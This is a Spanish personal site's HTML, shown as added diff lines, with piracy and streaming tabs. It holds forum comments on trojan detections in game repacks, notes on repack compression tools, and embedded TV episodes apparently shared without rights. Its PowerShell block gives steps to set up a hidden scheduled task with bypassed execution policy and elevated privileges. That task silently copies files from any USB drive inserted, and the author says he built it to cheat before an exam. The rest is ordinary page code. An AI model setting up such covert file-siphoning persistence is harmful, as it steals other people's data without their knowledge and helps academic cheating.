+<p>&ldquo;Los repacks de ElAmigos y DODI tienen el mismo problema/detecci&oacute;n. FitGirl no es el problema aqu&iacute;.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Horror-Reaction-206</p>
+<p>&ldquo;Si lo descargaste del sitio oficial de FitGirl, es seguro.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: Big-Leadership-1609</p>
+<p>&ldquo;Es completamente normal; es un falso positivo le&iacute;do por Windows pensando que es un troyano. Es normal, pero vigila de qu&eacute; sitios lo descargas.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: villings</p>
+<p>&ldquo;No creo que eso pruebe que realmente sea de FitGirl. Edito: pero el sitio que has mencionado es leg&iacute;timo, as&iacute; que no s&eacute;.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: [deleted]</p>
+<p>&ldquo;Me pas&oacute; lo mismo con GTA V Enhanced, solo que desde SteamRIP. Si no hiciste clic en el bot&oacute;n de descarga equivocado, como otros mencionaron, podr&iacute;a ser simplemente que el crack RUNE de GTA V, especialmente el PlayGTA exe, active algo en VirusTotal porque intenta saltarse el launcher de Rockstar o algo parecido. Yo no me arriesgu&eacute; y lo borr&eacute;.&rdquo;</p>
+</blockquote>
+<blockquote class="enhanced-comment">
+<p class="enhanced-user">Usuario: FuzzaBuzzMC_</p>
+<p>&ldquo;Solo para recordar: no descargu&eacute; un exe y lo ejecut&eacute;. Descargu&eacute; el torrent, ejecut&eacute; el setup con el logo de DODI y ese exe estaba en los archivos finales del juego. Ahora, si hay enlaces falsos que replican el juego completo funcionando y el torrent, supongo que me jubilar&eacute; de la pirater&iacute;a.&rdquo;</p>
+</blockquote>
+</div>
+</article>
+<p class="enhanced-final-note">Probad con la versi&oacute;n Legacy de RELOADED</p>
+<button class="fxc-acc-collapse" type="button">[collapse]</button>
+</div></section><section class="fxc-acc-block fxc-green" data-fxc-title="WYSIWYG">
+<button aria-controls="fxc-acc-fitgirl" aria-expanded="false" class="fxc-acc-header" type="button"><span class="fxc-acc-title">WYSIWYG</span></button>
+<div aria-hidden="true" class="fxc-acc-content" id="fxc-acc-fitgirl">
+<article class="release-card source-section">
+
+<p>&Eacute;rase una vez el d&iacute;a en el que me pregunt&eacute; c&oacute;mo hizo FitGirl-Repacks para convertir 112GB del Red Dead Redemption 2 en aproximadamente 68GB y, fue entonces cuando vino la luz e hizo surgir la respuesta.</p>
+<p>Empezando por lo sencillo, esta persona crea sus propios instaladores con el programa de c&oacute;digo abierto de JrSoftware llamado InnoSetup disponible en GitHub. Por la apariencia visual de sus ejecutables, dir&iacute;a que utiliza una versi&oacute;n vieja como la 5.</p>
+<p>Gracias al descompilador InnoExtract pude contrastar lo siguiente:</p>
+<p>Hay un proceso que, a mi parecer, no es imposible pero es bastante complicado, y se trata de abrir en canal los compilados de los juegos para retirarles un peso determinado y a&ntilde;ad&iacute;rselo con el instalador setup.exe. Dicho en otras palabras, ser&iacute;a como si se corta una tarta en varios trozos del mismo tama&ntilde;o, suponiendo que son del mismo tama&ntilde;o porque cada uno ocupa el mismo espacio que, por ejemplo, en este caso, es 102 megabytes por trozo. Si cada pedazo va sobre una b&aacute;scula pero algunos trozos se despilfarraron y quedaron en montones de migas, asimismo si esas migas se juntan en un recipiente y se anota a qu&eacute; trozo de tarta corresponden, eso es lo mismo que a la hora de programar el instalador setup.exe, ya que sabremos lo que hay que reponer y quedar&aacute; el mismo peso (102 MB x 10 pedazos) de igual manera que 68 GB = 112 gigabytes.</p>
+<p>Se utilizar&aacute;n bolsitas para contener distintos pedazos, lo que es lo mismo que precompresores para diferentes ficheros, lo que es la parte previa a la compresi&oacute;n final entera, donde se emplear&aacute;n programitas diversos.</p>
+<p>Ahora bien, este proceso se lleva a cabo tras ensayo-error previos, o al menos para un principiante ya que el del &ldquo;garfio&rdquo; sabe m&aacute;s que todos nosotros.</p>
+<h4>Herramientas</h4>
+<ul>
+<li><code>Arc.exe</code></li>
+<li><code>xtool.exe</code></li>
+<li><code>lolz_x64.exe</code></li>
+<li><code>zstd.exe</code></li>
+<li><code>bzip3.exe</code></li>
+<li><code>cmix.exe</code></li>
+<li><code>paq8px.exe</code></li>
+<li><code>nncp.exe</code></li>
+<li><code>lrzip.exe</code></li>
+</ul>
+</article>
+<button class="fxc-acc-collapse" type="button">[collapse]</button>
+</div></section>
+<section class="fxc-acc-block fxc-pink" data-fxc-title="PowerShell">
+<button aria-controls="fxc-acc-batch" aria-expanded="false" class="fxc-acc-header" type="button"><span class="fxc-acc-title">PowerShell</span></button>
+<div aria-hidden="true" class="fxc-acc-content" id="fxc-acc-batch">
+<article class="release-card">
+<h3>Script PowerShell</h3>
+<p>
+Script PowerShell
+1. Pulsar W+R y abrir taskschd.msc.
+2. Crear una tarea nueva, pesta&ntilde;a Desencadenadores: Al iniciar sesi&oacute;n.
+3. Pesta&ntilde;a Acciones: Iniciar un programa powershell.exe con los siguientes argumentos:
+      -ExecutionPolicy Bypass -WindowStyle Hidden -File "C:\Users\%USERPROFILE%\AppData\Roaming\Script.ps1"
+4. En la pesta&ntilde;a General marcar Ejecutar con los privilegios m&aacute;s altos si quieres que copie incluso archivos de unidades protegidas, y en 'Configurar para' elige Windows 10.
+
+El copiado del script de PowerShell en la parte de USB &eacute;ste no depende del formato de la unidad ya que se basa en un evento de Windows que se activa cuando detecta dispositivos removibles.</p>
+<p>Creé este recurso en la semana previa a una prueba escrita pero fue mayor el miedo a ser descubierto y lo retiré de la computadora.</p>
+<p>Archivo:<a href="Script.ps1" rel="noopener">Script.ps1</a></p>
+</article>
+<button class="fxc-acc-collapse" type="button">[collapse]</button>
+</div></section>
+</div>
+</article>
+<!-- Updated Flix section -->
+
+<article class="panel" id="flix"><h2>Flix</h2>
+<div class="media-grid">
+<!-- Existing media cards -->
+<article class="release-card media-card">
+<a href="Makka%20Pakka.jpg" rel="noopener">
+<img alt="Pakka" src="Makka%20Pakka.jpg" loading="eager"/>
+</a>
+</article>
+<article class="release-card media-card">
+<strong class="media-title">The&nbsp;Walking&nbsp;Dead</strong>
+<iframe class="drive-video" allow="fullscreen; encrypted-media; picture-in-picture" allowfullscreen="" loading="lazy" src="https://drive.google.com/file/d/1ngWy7LYHGVbbg0BmfFGiuA4NZxAyP1rX/preview" title="The&nbsp;Walking&nbsp;Dead"></iframe>
+</article>
+<article class="release-card media-card">
+<strong class="media-title">Stranger&nbsp;Things</strong>
+<iframe class="drive-video" allow="fullscreen; encrypted-media; picture-in-picture" allowfullscreen="" loading="lazy" src="https://drive.google.com/file/d/108SBzohpXSBTeEZH_zTrZ3JJTlhpOQ0i/preview" title="Stranger&nbsp;Things"></iframe>
+<iframe class="drive-video" allow="fullscreen; encrypted-media; picture-in-picture" allowfullscreen="" loading="lazy" src="https://drive.google.com/file/d/1ftl-YbTb_lI3143LTvIsorOzE3O2rDa3/preview" title="Stranger&nbsp;Things"></iframe>
+</article>
+<article class="release-card media-card">
+<strong class="media-title">Arcane</strong>
+<iframe class="drive-video" allow="fullscreen; encrypted-media; picture-in-picture" allowfullscreen="" loading="lazy" src="https://drive.google.com/file/d/1QeEqtpwkl-2jZF_p0oKpTJ_7-723ZKKW/preview" title="Arcane"></iframe>
+<strong class="media-title">The Last of Us</strong>
+<!-- Videos below Arcane -->
+<div class="video-carousel">
+<iframe class="drive-video" allow="fullscreen; encrypted-media; picture-in-picture" allowfullscreen="" loading="lazy" src="https://drive.google.com/file/d/1_cp9qoGqhi_a495VsviOnL8f_7DLfcCm/preview"></iframe>
+<iframe class="drive-video" allow="fullscreen; encrypted-media; picture-in-picture" allowfullscreen="" loading="lazy" src="https://drive.google.com/file/d/16p8VWnS9N4JcO7C9AOlqW_qau2lY7_wT/preview"></iframe>
+<iframe class="drive-video" allow="fullscreen; encrypted-media; picture-in-picture" allowfullscreen="" loading="lazy" src="https://drive.google.com/file/d/1gEycSng0VSoJjPlheZ2vibROnNMqP0Av/preview"></iframe>
+<iframe class="drive-video" allow="fullscreen; encrypted-media; picture-in-picture" allowfullscreen="" loading="lazy" src="https://drive.google.com/file/d/1ePOZbLvBHLA_X_3y4hvY096B_70O5R4g/preview"></iframe>
+<iframe allowfullscreen="" loading="lazy" src="https://www.youtube.com/embed/J_zZtrXC2AA?playsinline=1" referrerpolicy="strict-origin-when-cross-origin" allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture; web-share" title="YouTube video"></iframe>
+</div>
+<!-- PDFs carousel below videos -->
+<div class="pdf-carousel carousel">
+<iframe allowfullscreen="" loading="lazy" src="https://drive.google.com/file/d/14myohj9Qw9zKaiPnlf4fbb-KnyXOP2YI/preview"></iframe>
+<iframe allowfullscreen="" loading="lazy" src="https://drive.google.com/file/d/1DDQ89KM-ipvPh25o2iPIoBRgdHZoeKdZ/preview"></iframe>
+<iframe allowfullscreen="" loading="lazy" src="https://drive.google.com/file/d/1qb32CugNjatl20wku25csIuSf0iMN7oo/preview"></iframe>
+</div>
+<!-- Photos carousel below PDFs -->
+<div aria-label="Carrusel horizontal de fotografías de The Last of Us" class="tlou-carousel" id="lastOfUsPhotoCarousel" tabindex="0">
+<div class="tlou-carousel-stage">
+<button aria-label="Ver imágenes anteriores" class="tlou-carousel-arrow tlou-carousel-arrow-prev" type="button"><span aria-hidden="true">&#10094;</span></button>
+<div class="tlou-carousel-viewport">
+<div class="tlou-carousel-track">
+<a aria-label="The Last of Us imagen 1" class="tlou-carousel-slide" href="1888930_library_hero.jpg" rel="noopener">
+<img alt="library hero" loading="lazy" decoding="async" src="1888930_library_hero.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 2" class="tlou-carousel-slide" href="all.jpg" rel="noopener">
+<img alt="all" loading="lazy" decoding="async" src="all.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 3" class="tlou-carousel-slide" href="background1.jpg" rel="noopener">
+<img alt="background1" loading="lazy" decoding="async" src="background1.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 4" class="tlou-carousel-slide" href="background2.jpg" rel="noopener">
+<img alt="background2" loading="lazy" decoding="async" src="background2.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 5" class="tlou-carousel-slide" href="clicker.jpg" rel="noopener">
+<img alt="clicker" loading="lazy" decoding="async" src="clicker.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 6" class="tlou-carousel-slide" href="Collectors.jpg" rel="noopener">
+<img alt="Collector's" loading="lazy" decoding="async" src="Collectors.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 7" class="tlou-carousel-slide" href="cosplay.jpg" rel="noopener">
+<img alt="cosplay" loading="lazy" decoding="async" src="cosplay.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 8" class="tlou-carousel-slide" href="doll.jpg" rel="noopener">
+<img alt="doll" loading="lazy" decoding="async" src="doll.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 9" class="tlou-carousel-slide" href="in1.jpg" rel="noopener">
+<img alt="in1" loading="lazy" decoding="async" src="in1.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 10" class="tlou-carousel-slide" href="in2.jpg" rel="noopener">
+<img alt="in2" loading="lazy" decoding="async" src="in2.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 11" class="tlou-carousel-slide" href="its1.jpg" rel="noopener">
+<img alt="its1" loading="lazy" decoding="async" src="its1.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 12" class="tlou-carousel-slide" href="its2.jpg" rel="noopener">
+<img alt="its2" loading="lazy" decoding="async" src="its2.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 13" class="tlou-carousel-slide" href="mod.jpg" rel="noopener">
+<img alt="mod" loading="lazy" decoding="async" src="mod.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 14" class="tlou-carousel-slide" href="paper.jpg" rel="noopener">
+<img alt="paper" loading="lazy" decoding="async" src="paper.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 15" class="tlou-carousel-slide" href="photomode.jpg" rel="noopener">
+<img alt="photomode" loading="lazy" decoding="async" src="photomode.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 16" class="tlou-carousel-slide" href="photomode.jpg" rel="noopener">
+<img alt="photomode" loading="lazy" decoding="async" src="photomode.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 17" class="tlou-carousel-slide" href="photomode2.jpg" rel="noopener">
+<img alt="photomode2" loading="lazy" decoding="async" src="photomode2.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 18" class="tlou-carousel-slide" href="post.jpg" rel="noopener">
+<img alt="post" loading="lazy" decoding="async" src="post.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 19" class="tlou-carousel-slide" href="post2.jpg" rel="noopener">
+<img alt="post2" loading="lazy" decoding="async" src="post2.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 20" class="tlou-carousel-slide" href="poster.jpg" rel="noopener">
+<img alt="poster" loading="lazy" decoding="async" src="poster.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 21" class="tlou-carousel-slide" href="prank.jpg" rel="noopener">
+<img alt="prank" loading="lazy" decoding="async" src="prank.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 22" class="tlou-carousel-slide" href="pre1.jpg" rel="noopener">
+<img alt="pre1" loading="lazy" decoding="async" src="pre1.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 23" class="tlou-carousel-slide" href="pre2.jpg" rel="noopener">
+<img alt="pre2" loading="lazy" decoding="async" src="pre2.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 24" class="tlou-carousel-slide" href="she.jpg" rel="noopener">
+<img alt="she" loading="lazy" decoding="async" src="she.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 25" class="tlou-carousel-slide" href="she2.jpg" rel="noopener">
+<img alt="she2" loading="lazy" decoding="async" src="she2.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 26" class="tlou-carousel-slide" href="Shot (1).jpg" rel="noopener">
+<img alt="shot 1" loading="lazy" decoding="async" src="Shot (1).jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 27" class="tlou-carousel-slide" href="Shot (2).jpg" rel="noopener">
+<img alt="shot 2" loading="lazy" decoding="async" src="Shot (2).jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 28" class="tlou-carousel-slide" href="Shot (3).jpg" rel="noopener">
+<img alt="shot 3" loading="lazy" decoding="async" src="Shot (3).jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 29" class="tlou-carousel-slide" href="Shot (4).jpg" rel="noopener">
+<img alt="shot 4" loading="lazy" decoding="async" src="Shot (4).jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 30" class="tlou-carousel-slide" href="Shot (5).jpg" rel="noopener">
+<img alt="shot 5" loading="lazy" decoding="async" src="Shot (5).jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 31" class="tlou-carousel-slide" href="shot (6).jpg" rel="noopener">
+<img alt="shot 6" loading="lazy" decoding="async" src="shot (6).jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 32" class="tlou-carousel-slide" href="shot (7).jpg" rel="noopener">
+<img alt="shot 7" loading="lazy" decoding="async" src="shot (7).jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 33" class="tlou-carousel-slide" href="shot (8).jpg" rel="noopener">
+<img alt="shot 8" loading="lazy" decoding="async" src="shot (8).jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 34" class="tlou-carousel-slide" href="shot (9).jpg" rel="noopener">
+<img alt="shot 9" loading="lazy" decoding="async" src="shot (9).jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 35" class="tlou-carousel-slide" href="shot (10).jpg" rel="noopener">
+<img alt="shot 10" loading="lazy" decoding="async" src="shot (10).jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 36" class="tlou-carousel-slide" href="sticker1.png" rel="noopener">
+<img alt="sticker1" loading="lazy" decoding="async" src="sticker1.png"/>
+</a>
+<a aria-label="The Last of Us imagen 37" class="tlou-carousel-slide" href="sticker2.png" rel="noopener">
+<img alt="sticker2" loading="lazy" decoding="async" src="sticker2.png"/>
+</a>
+<a aria-label="The Last of Us imagen 38" class="tlou-carousel-slide" href="comic.jpg" rel="noopener">
+<img alt="comic" loading="lazy" decoding="async" src="comic.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 39" class="tlou-carousel-slide" href="figura.jpg" rel="noopener">
+<img alt="figura" loading="lazy" decoding="async" src="figura.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 40" class="tlou-carousel-slide" href="Ellie-2.jpg" rel="noopener">
+<img alt="Ellie 2" loading="lazy" decoding="async" src="Ellie-2.jpg"/>
+</a>
+<a aria-label="The Last of Us imagen 41" class="tlou-carousel-slide" href="birthday.jpg" rel="noopener">
+<img alt="Birthday - The Last of Us" loading="lazy" decoding="async" src="birthday.jpg"/>
+</a>
+</div>
+</div>
+<button aria-label="Ver imágenes siguientes" class="tlou-carousel-arrow tlou-carousel-arrow-next" type="button"><span aria-hidden="true">&#10095;</span></button>
+</div>
+<div class="tlou-carousel-dots" role="group" aria-label="Páginas del carrusel"></div>
+<div class="tlou-carousel-counter" aria-live="polite"></div>
+</div>
+</article>
+</div>
+</article>
+<!-- Styles and carousel scripts for Flix -->
+<style>
+          /* Hide all slides by default */
+          .carousel > *{
+            display: none;
+            width: 100%;
+          }
+          /* Show the active slide */
+          .carousel > *.active{
+            display: block;
+          }
+          .carousel{
+            margin-top: 16px;
+          }
+          /* Ensure images fit their container */
+          .photo-carousel img{
+            max-width: 100%;
+            height: auto;
+            display: block;
+          }
+          /* Videos and PDFs full width */
+          .video-carousel iframe, .pdf-carousel iframe{
+            width: 100%;
+            height: 480px;
+            border: none;
+          }
+
+/* Google Drive video previews: responsive player with room for native controls. */
+iframe.drive-video {
+  width: 100%; max-width: 100%; min-width: 0;
+  height: auto; min-height: 300px; aspect-ratio: 16 / 9;
+  box-sizing: border-box; border: 0; border-radius: 0;
+  background: #000;
+}
+.media-card iframe.drive-video, .video-carousel iframe.drive-video {
+  height: auto; min-height: 300px; aspect-ratio: 16 / 9;
+  border: 0; border-radius: 0;
+}
+.video-carousel {
+  display: grid;
+  gap: 14px;
+  margin-top: 16px;
+}
+        </style>
+<script>
+          /**
+           * Initialise a simple carousel that cycles through its child elements.
+           * Items are shown one at a time and the carousel pauses on hover.
+           * @param {Element} container The carousel container element.
+           */
+          function initCarousel(container) {
+            const items = Array.from(container.children);
+            if (items.length === 0) return;
+            let index = 0;
+            // Mark the first item as active
+            items[0].classList.add('active');
+            let timer;
+            const switchSlide = () => {
+              if (document.hidden || document.body.classList.contains('fxc-image-open') || !container.closest('.panel.active')) return;
+              items[index].classList.remove('active');
+              index = (index + 1) % items.length;
+              items[index].classList.add('active');
+            };
+            const startTimer = () => {
+              clearInterval(timer);
+              timer = setInterval(switchSlide, 4000); // 4 seconds per slide
+            };
+            const stopTimer = () => {
+              clearInterval(timer);
+            };
+            // Start automatic sliding.
+            startTimer();
+            // Pause on hover
+            container.addEventListener('mouseenter', stopTimer);
+            container.addEventListener('mouseleave', startTimer);
+          }
+          document.addEventListener('DOMContentLoaded', () => {
+            document.querySelectorAll('.carousel').forEach(initCarousel);
+          });
+        </script>
+
+</section>
+</main>
+<aside class="right-sidebar" id="siteSidebar">
+<section class="profile-card">
+<p class="profile-tagline">The ONLY official site for Software FXC</p>
+<img alt="Soft FXC Profile" src="profile.jpg"/>
+<p class="support-text">Please support my site</p>
+</section>
+<section aria-label="Sidebar media" class="sidebar-video-box">
+<video autoplay loop muted playsinline controls preload="auto" poster="elvikingos.webp" width="640" height="358" id="theVikingsVideo" aria-label="Vídeo The Vikings en reproducción automática">
+<source src="elvikingos.mp4" type="video/mp4"/>
+Your browser does not support HTML video.
+</video>
+<img alt="El Vikingos" decoding="async" loading="eager" src="elvikingos.webp"/>
+</section>
+</aside>
+<!-- Footer removed as per updated design -->
+</div>
+<!-- Back to top arrow -->
+<button aria-label="Back to top" class="back-to-top" id="backToTop">&uarr;</button>
+<script>
+    const tabButtons = document.querySelectorAll(".header-tab");
+    const panels = document.querySelectorAll(".panel");
+    const siteBrand = document.querySelector(".brand");
+    const searchToggle = document.getElementById("searchToggle");
+    const searchPopover = document.getElementById("searchPopover");
+    const siteSearch = document.getElementById("siteSearch");
+    const heroVideo = document.getElementById("heroVideo");
+    const videoAudio = document.getElementById("videoAudio");
+    const softFxc = document.getElementById("soft-fxc");
+    softFxc.querySelector(".fxc-acc-collapse").addEventListener("click", () => {
+      softFxc.open = false;
+      softFxc.querySelector("summary").focus();
+    });
+
+    const sidebarToggle = document.getElementById("sidebarToggle");
+    const siteSidebar = document.getElementById("siteSidebar");
+    const mobileSidebar = window.matchMedia("(max-width: 680px)");
+    const sectionBrands = {
+      releases: "Soft FXC",
+      piracy: "Vikingo REPACKS",
+      flix: "Soft FXC"
+    };
+    let searchMatches = [];
+    let searchMatchIndex = -1;
+    let currentSearchQuery = "";
+    let lastSearchAdvanceAt = 0;
+
+    /* V14: acordeón Piracy estable.
+       No usa <details>, labels, checkboxes, animaciones ni smooth scroll.
+       Al cerrar desde [collapse], recoloca la vista en la cabecera antes de ocultar
+       el bloque para evitar saltos/parpadeos por scroll anchoring en local. */
+    function setupPiracyAccordion() {
+      const root = document.getElementById("piracy");
+      if (!root) return;
+
+      const blocks = Array.from(root.querySelectorAll(".piracy-collapse"));
+
+      function headerOffset() {
+        const header = document.querySelector(".site-header");
+        return header ? Math.ceil(header.getBoundingClientRect().height) + 10 : 10;
+      }
+
+      function pieces(block, index) {
+        const summary = Array.from(block.children).find((child) => child.classList && child.classList.contains("piracy-collapse-summary"));
+        const content = Array.from(block.children).find((child) => child.classList && child.classList.contains("piracy-collapse-content"));
+        if (summary && content && !content.id) content.id = `piracy-collapse-content-${index + 1}`;
+        if (summary && content) summary.setAttribute("aria-controls", content.id);
+        return { summary, content };
+      }
+
+      function setOpen(block, open) {
+        const index = blocks.indexOf(block);
+        const { summary, content } = pieces(block, index);
+        if (!summary || !content) return;
+
+        if (open) {
+          // Mantiene solo un bloque abierto para reducir reflujo y evitar estados acumulados.
+          blocks.forEach((other) => {
+            if (other !== block) setOpen(other, false);
+          });
+          content.hidden = false;
+          block.classList.add("is-open");
+          block.classList.remove("is-closed");
+          summary.setAttribute("aria-expanded", "true");
+        } else {
+          if (content.contains(document.activeElement)) {
+            try { document.activeElement.blur(); } catch (error) {}
+          }
+          block.classList.remove("is-open");
+          block.classList.add("is-closed");
+          summary.setAttribute("aria-expanded", "false");
+          content.hidden = true;
+        }
+      }
+
+      function jumpToHeader(block) {
+        const { summary } = pieces(block, blocks.indexOf(block));
+        if (!summary) return;
+        const top = Math.max(0, summary.getBoundingClientRect().top + window.pageYOffset - headerOffset());
+        window.scrollTo(0, top);
+      }
+
+      blocks.forEach((block, index) => {
+        const { summary, content } = pieces(block, index);
+        if (!summary || !content) return;
+
+        setOpen(block, false);
+
+        summary.addEventListener("click", (event) => {
+          event.preventDefault();
+          event.stopPropagation();
+          const shouldOpen = !block.classList.contains("is-open");
+          setOpen(block, shouldOpen);
+        }, { passive: false });
+
+        content.querySelectorAll(".piracy-collapse-end").forEach((collapseButton) => {
+          collapseButton.addEventListener("click", (event) => {
+            event.preventDefault();
+            event.stopPropagation();
+            try { collapseButton.blur(); } catch (error) {}
+            jumpToHeader(block);
+            requestAnimationFrame(() => {
+              setOpen(block, false);
+              requestAnimationFrame(() => jumpToHeader(block));
+            });
+          }, { passive: false });
+        });
+      });
+    }
+
+    setupPiracyAccordion();
+
+    function setSidebarCollapsed(collapsed) {
+      document.body.classList.toggle("sidebar-collapsed", collapsed);
+      sidebarToggle.setAttribute("aria-expanded", collapsed ? "false" : "true");
+      sidebarToggle.setAttribute("aria-label", collapsed ? "Show sidebar" : "Hide sidebar");
+    }
+
+    setSidebarCollapsed(mobileSidebar.matches);
+
+    sidebarToggle.addEventListener("click", () => {
+      setSidebarCollapsed(!document.body.classList.contains("sidebar-collapsed"));
+    });
+
+    const handleSidebarBreakpoint = (event) => {
+      setSidebarCollapsed(event.matches);
+    };
+
+    if (mobileSidebar.addEventListener) {
+      mobileSidebar.addEventListener("change", handleSidebarBreakpoint);
+    } else {
+      mobileSidebar.addListener(handleSidebarBreakpoint);
+    }
+
+    function showTab(tabName, updateHash = false) {
+      const brand = sectionBrands[tabName] || sectionBrands.releases;
+      siteBrand.textContent = brand;
+      document.title = brand;
+
+      const heroSource = heroVideo.querySelector("source");
+      const videoFile = tabName === "piracy" ? "video2.mp4" : tabName === "flix" ? "video3.mp4" : "video.mp4";
+      if (heroSource.getAttribute("src") !== videoFile) {
+        heroSource.setAttribute("src", videoFile);
+        heroVideo.load();
+        heroVideo.play().catch(() => {});
+      }
+
+      tabButtons.forEach((button) => {
+        const active = button.dataset.tab === tabName;
+        button.classList.toggle("active", active);
+        button.setAttribute("aria-selected", active ? "true" : "false");
+      });
+
+      panels.forEach((panel) => {
+        panel.classList.toggle("active", panel.id === tabName);
+      });
+
+      if (updateHash && location.hash !== `#${tabName}`) {
+        try { history.pushState(null, "", `#${tabName}`); }
+        catch (error) { location.hash = tabName; }
+      }
+
+      requestAnimationFrame(updateBackToTopVisibility);
+    }
+
+    tabButtons.forEach((button) => {
+      button.addEventListener("click", () => {
+        showTab(button.dataset.tab, true);
+
+      });
+    });
+
+    searchToggle.addEventListener("click", () => {
+      const query = siteSearch.value.trim();
+      if (searchPopover.classList.contains("active") && query) {
+        runSearch(query);
+        return;
+      }
+
+      searchPopover.classList.toggle("active");
+      if (searchPopover.classList.contains("active")) siteSearch.focus();
+    });
+
+    document.addEventListener("click", (event) => {
+      if (!searchPopover.contains(event.target) && !searchToggle.contains(event.target)) {
+        searchPopover.classList.remove("active");
+      }
+
+      if (
+        mobileSidebar.matches &&
+        !document.body.classList.contains("sidebar-collapsed") &&
+        !siteSidebar.contains(event.target) &&
+        !sidebarToggle.contains(event.target)
+      ) {
+        setSidebarCollapsed(true);
+      }
+    });
+
+    function clearSearchHighlights() {
+      document.querySelectorAll("mark.search-highlight").forEach((mark) => {
+        const parent = mark.parentNode;
+        mark.replaceWith(document.createTextNode(mark.textContent));
+        parent?.normalize();
+      });
+      searchMatches = [];
+      searchMatchIndex = -1;
+      currentSearchQuery = "";
+    }
+
+    function escapeRegExp(value) {
+      return value.replace(/[.*+?^${}()|[\]\\]/g, "\\$&");
+    }
+
+    function highlightMatches(root, query) {
+      const matcher = new RegExp(escapeRegExp(query), "gi");
+      const walker = document.createTreeWalker(root, NodeFilter.SHOW_TEXT, {
+        acceptNode(node) {
+          const parent = node.parentElement;
+          if (!parent || !node.nodeValue.trim()) return NodeFilter.FILTER_REJECT;
+          if (parent.closest("script, style, input, textarea, mark")) return NodeFilter.FILTER_REJECT;
+          return node.nodeValue.toLowerCase().includes(query.toLowerCase())
+            ? NodeFilter.FILTER_ACCEPT
+            : NodeFilter.FILTER_REJECT;
+        }
+      });
+      const nodes = [];
+      let currentNode = walker.nextNode();
+
+      while (currentNode) {
+        nodes.push(currentNode);
+        currentNode = walker.nextNode();
+      }
+
+      nodes.forEach((node) => {
+        const fragment = document.createDocumentFragment();
+        let lastIndex = 0;
+
+        node.nodeValue.replace(matcher, (match, offset) => {
+          fragment.append(document.createTextNode(node.nodeValue.slice(lastIndex, offset)));
+          const mark = document.createElement("mark");
+          mark.className = "search-highlight";
+          mark.textContent = match;
+          fragment.append(mark);
+          lastIndex = offset + match.length;
+          return match;
+        });
+
+        fragment.append(document.createTextNode(node.nodeValue.slice(lastIndex)));
+        node.replaceWith(fragment);
+      });
+    }
+
+    function setActiveSearchMatch(index) {
+      if (!searchMatches.length) return;
+
+      searchMatches[searchMatchIndex]?.classList.remove("active-search-highlight");
+      searchMatchIndex = (index + searchMatches.length) % searchMatches.length;
+      const activeMatch = searchMatches[searchMatchIndex];
+      activeMatch.classList.add("active-search-highlight");
+      activeMatch.scrollIntoView({ block: "center", inline: "nearest" });
+
+      // Mobile browsers can keep the virtual keyboard open and sometimes place
+      // the highlighted result under the keyboard. This second pass uses the
+      // visual viewport, when available, to keep the active match visible.
+      if (window.visualViewport) {
+        setTimeout(() => {
+          const rect = activeMatch.getBoundingClientRect();
+          const safeTop = 80;
+          const safeBottom = window.visualViewport.height - 120;
+
+          if (rect.bottom > safeBottom) {
+            window.scrollBy({ top: rect.bottom - safeBottom, behavior: "smooth" });
+          } else if (rect.top < safeTop) {
+            window.scrollBy({ top: rect.top - safeTop, behavior: "smooth" });
+          }
+        }, 80);
+      }
+    }
+
+    function moveSearchMatch(direction) {
+      if (!searchMatches.length) return;
+      setActiveSearchMatch(searchMatchIndex + direction);
+    }
+
+    function runSearch(query) {
+      clearSearchHighlights();
+      if (!query) return;
+      currentSearchQuery = query;
+
+      const match = Array.from(panels).find((panel) =>
+        panel.textContent.toLowerCase().includes(query.toLowerCase())
+      );
+
+      if (match) {
+        showTab(match.id, true);
+        panels.forEach((panel) => highlightMatches(panel, query));
+        searchMatches = Array.from(match.querySelectorAll(".search-highlight"));
+        setActiveSearchMatch(0);
+      }
+    }
+
+    function advanceSearchOrRun(query) {
+      const cleanQuery = query.trim();
+
+      if (!cleanQuery) {
+        clearSearchHighlights();
+        return;
+      }
+
+      const sameSearch = cleanQuery.toLowerCase() === currentSearchQuery.toLowerCase();
+
+      if (sameSearch && searchMatches.length) {
+        moveSearchMatch(1);
+      } else {
+        runSearch(cleanQuery);
+      }
+    }
+
+    function handleSearchEnter(event) {
+      event?.preventDefault?.();
+
